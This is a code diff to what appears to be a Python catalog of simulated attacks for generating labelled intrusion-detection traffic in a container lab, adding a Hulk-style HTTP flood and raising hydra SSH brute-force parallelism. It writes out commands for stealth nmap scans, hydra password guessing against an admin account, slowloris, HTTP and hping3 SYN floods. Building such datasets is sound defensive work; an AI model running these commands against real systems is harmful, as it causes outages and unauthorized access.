@@ -97,9 +97,12 @@ CATALOG: dict[str, Attack] = {a.id: a for a in [
            "nmap -sS -T1 (one probe every 15 s) on 3 ports of 2 servers - built to slip under thresholds",
            100, (ATTACKER,), (WEB, SSH)),
     Attack("ssh_bruteforce", "SSH brute force (hydra)", "BruteForce", "T1110", "Brute Force",
-           "hydra tries a 181-word password list for user admin on the SSH server", 90, (ATTACKER,), (SSH,)),
+           "hydra tries a 181-word password list for user admin on the SSH server (8 at a time)", 120, (ATTACKER,), (SSH,)),
     Attack("slowloris", "Slow HTTP DoS (slowloris)", "DoS", "T1499", "Endpoint Denial of Service",
            "holds 200 half-open HTTP requests to the intranet web server for 60 s", 60, (ATTACKER,), (WEB,)),
+    Attack("http_flood", "HTTP flood (Hulk-style)", "DoS", "T1499", "Endpoint Denial of Service",
+           "30 threads hammer the intranet web server with uncacheable GET requests for 30 s (like CIC-IDS2017's "
+           "DoS Hulk)", 35, (ATTACKER,), (WEB,)),
     Attack("ddos", "SYN flood from 3 bots (hping3)", "DDoS", "T1498", "Network Denial of Service",
            "three bot containers SYN-flood the web server at a moderate rate for about 20 s", 25, tuple(BOTS), (WEB,)),
     Attack("webattack", "Web attacks (SQLi, XSS, login guessing)", "WebAttack", "T1190",
@@ -125,9 +128,12 @@ def build(attack_id: str) -> list[tuple[str, str]]:
     elif a.id == "stealth_scan":
         cmds = [(cname(srcs[0]), f"nmap -sS -T1 -p 22,80,443 -n --max-retries 0 {T}")]
     elif a.id == "ssh_bruteforce":
-        cmds = [(cname(srcs[0]), f"hydra -l admin -P /opt/wr/passwords.txt -t 4 -I -V ssh://{tgts[0]}")]
+        # -t 8 parallel logins, each its own SSH connection; the 181-word list ends with the right password
+        cmds = [(cname(srcs[0]), f"hydra -l admin -P /opt/wr/passwords.txt -t 8 -I -V ssh://{tgts[0]}")]
     elif a.id == "slowloris":
         cmds = [(cname(srcs[0]), f"python3 -u /opt/wr/slowloris.py {tgts[0]} 80 200 60")]
+    elif a.id == "http_flood":
+        cmds = [(cname(srcs[0]), f"python3 -u /opt/wr/httpflood.py {tgts[0]} 30 30")]
     elif a.id == "ddos":
         cmds = [(cname(s), f"timeout 20 hping3 -S -p 80 -i u4000 {tgts[0]} 2>&1 | tail -n 3") for s in srcs]
     elif a.id == "webattack":
